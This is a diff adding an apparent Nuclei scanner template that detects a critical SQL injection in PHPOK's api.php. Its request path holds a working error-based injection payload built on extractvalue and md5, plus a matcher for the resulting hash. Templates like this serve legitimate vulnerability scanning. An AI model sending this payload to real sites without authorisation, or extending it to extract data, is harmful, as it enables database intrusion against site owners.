@@ -1,0 +1,29 @@
+id: phpok-sqli
+name: PHPOK - SQL Injection
+author: ritikchaddha
+severity: critical
+description: PHPOK contains a SQL injection vulnerability via a GET request. An attacker can possibly obtain sensitive information from a database, modify data, and execute unauthorized administrative operations in the context of the affected site.
+tags:
+- phpok
+- sqli
+- vuln
+- nuclei
+references:
+- https://cve.report/software/phpok/phpok
+info:
+  cwe-id: CWE-89
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  num: '999999999'
+requests:
+- method: GET
+  path:
+  - /api.php?c=project&f=index&token=1234&id=news&sort=1 and extractvalue(1,concat(0x7e,md5(999999999))) --+
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - c8c605999f3d8352d7bb792cf3fdb25b
